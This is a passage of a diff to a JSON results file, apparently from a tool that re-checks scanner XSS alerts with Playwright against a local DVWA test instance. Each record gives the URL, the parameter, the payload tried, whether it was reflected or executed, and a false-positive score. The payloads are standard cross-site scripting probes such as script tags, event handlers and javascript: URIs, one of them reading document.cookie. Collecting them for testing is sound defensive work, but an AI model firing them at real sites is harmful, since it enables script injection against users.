-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "<body onload=alert(1)>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "<iframe src=javascript:alert(1)>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "\"><script>alert(1)</script>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "'><script>alert(1)</script>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "\" onmouseover=alert(1) x=\"",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
-        },
-        {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "' onmouseover=alert(1) x='",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
-          "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
           "payload": "\"><img src=x onerror=alert(1)>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "</textarea><script>alert(1)</script>",
+          "payload": "<svg onload=alert(1)>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "</title><script>alert(1)</script>",
+          "payload": "\"><svg onload=alert(1)>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "</style><script>alert(1)</script>",
+          "payload": "';alert(1);'",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "<svg/onload=alert(1)>",
+          "payload": "\";alert(1);\"",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": ";alert(1)",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "'-alert(1)-'",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "<button onclick=alert(1)>",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "<body onload=alert(1)>",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "<iframe src=\"javascript:alert(1)\">",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "<input onfocus=alert(1) autofocus>",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
           "payload": "<details open ontoggle=alert(1)>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
           "payload": "<marquee onstart=alert(1)>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
+          "parameter": "include",
+          "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
+          "reflection_detected": true,
+          "executed": false,
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
           "payload": "javascript:alert(1)",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "javascript:alert(document.cookie)",
+          "payload": "<a href=\"javascript:alert(1)\">click</a>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "<ScRiPt>alert(1)</sCriPt>",
+          "payload": "</title><scrIpt>alert(1);</scRipt>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
           "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
           "parameter": "include",
-          "payload": "<script>alert&#40;1&#41;</script>",
+          "payload": "</textarea><scrIpt>alert(1);</scRipt>",
           "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
+        }
+      ]
+    },
+    {
+      "name": "Cross Site Scripting (Reflected)",
+      "risk": "High",
+      "confidence": "2",
+      "cweid": "79",
+      "classification": {
+        "label": "Likely False Positive",
+        "score": 0,
+        "triggered_rules": []
+      },
+      "features": {
+        "execution_confirmed": false,
+        "execution_count": 0,
+        "execution_ratio": 0.0,
+        "num_payloads_reflected": 0,
+        "reflection_ratio": 0.0,
+        "num_unescaped_reflections": 0,
+        "num_escaped_reflections": 0,
+        "original_zap_payload_reflected": false,
+        "context_diversity": 0,
+        "script_context": false,
+        "event_handler_context": false,
+        "attribute_context": false,
+        "text_context": false,
+        "escaped_payloads": 0,
+        "advanced_payloads_reflected": 0,
+        "risk": "High",
+        "confidence": "2",
+        "cwe": "79",
+        "method": "POST",
+        "parameter": "mtxMessage",
+        "total_payloads": 23,
+        "likely_exploitable_count": 0,
+        "likely_exploitable_ratio": 0.0
+      },
+      "instances": [
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "</pre><scrIpt>alert(1);</scRipt><pre>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
         },
         {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "<img src=x onerror=&#97;lert(1)>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "\"><svg><script>alert(1)</script></svg>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "\"><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
         },
         {
-          "url": "http://127.0.0.1:4280/vulnerabilities/csp/",
-          "parameter": "include",
-          "payload": "'\"><img src=x onerror=alert(1)>",
-          "reflection_detected": true,
-          "reflection_context": "ATTRIBUTE",
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "'><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
           "executed": false,
-          "confirmed_xss": false,
-          "notes": "WARNING: Payload reflected dangerously, but Playwright did not catch execution."
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<img src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "\"><img src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<svg onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "\"><svg onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "';alert(1);'",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "\";alert(1);\"",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": ";alert(1)",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "'-alert(1)-'",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<button onclick=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<body onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<iframe src=\"javascript:alert(1)\">",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<input onfocus=alert(1) autofocus>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<details open ontoggle=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<marquee onstart=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "javascript:alert(1)",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "<a href=\"javascript:alert(1)\">click</a>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "</title><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "mtxMessage",
+          "payload": "</textarea><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        }
+      ]
+    },
+    {
+      "name": "Cross Site Scripting (Reflected)",
+      "risk": "High",
+      "confidence": "2",
+      "cweid": "79",
+      "classification": {
+        "label": "Likely False Positive",
+        "score": 0,
+        "triggered_rules": []
+      },
+      "features": {
+        "execution_confirmed": false,
+        "execution_count": 0,
+        "execution_ratio": 0.0,
+        "num_payloads_reflected": 0,
+        "reflection_ratio": 0.0,
+        "num_unescaped_reflections": 0,
+        "num_escaped_reflections": 0,
+        "original_zap_payload_reflected": false,
+        "context_diversity": 0,
+        "script_context": false,
+        "event_handler_context": false,
+        "attribute_context": false,
+        "text_context": false,
+        "escaped_payloads": 0,
+        "advanced_payloads_reflected": 0,
+        "risk": "High",
+        "confidence": "2",
+        "cwe": "79",
+        "method": "POST",
+        "parameter": "txtName",
+        "total_payloads": 23,
+        "likely_exploitable_count": 0,
+        "likely_exploitable_ratio": 0.0
+      },
+      "instances": [
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "</pre><scrIpt>alert(1);</scRipt><pre>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "\"><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "'><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<img src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "\"><img src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<svg onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "\"><svg onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "';alert(1);'",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "\";alert(1);\"",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": ";alert(1)",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "'-alert(1)-'",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<button onclick=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<body onload=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<iframe src=\"javascript:alert(1)\">",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<input onfocus=alert(1) autofocus>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<details open ontoggle=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<marquee onstart=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<math><mtext><table><mglyph src=x onerror=alert(1)>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "javascript:alert(1)",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "<a href=\"javascript:alert(1)\">click</a>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "</title><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
+        },
+        {
+          "url": "http://127.0.0.1:4280/vulnerabilities/xss_s/",
+          "parameter": "txtName",
+          "payload": "</textarea><scrIpt>alert(1);</scRipt>",
+          "reflection_detected": false,
+          "executed": false,
+          "confirmed_xss": false
         }
       ]
     }
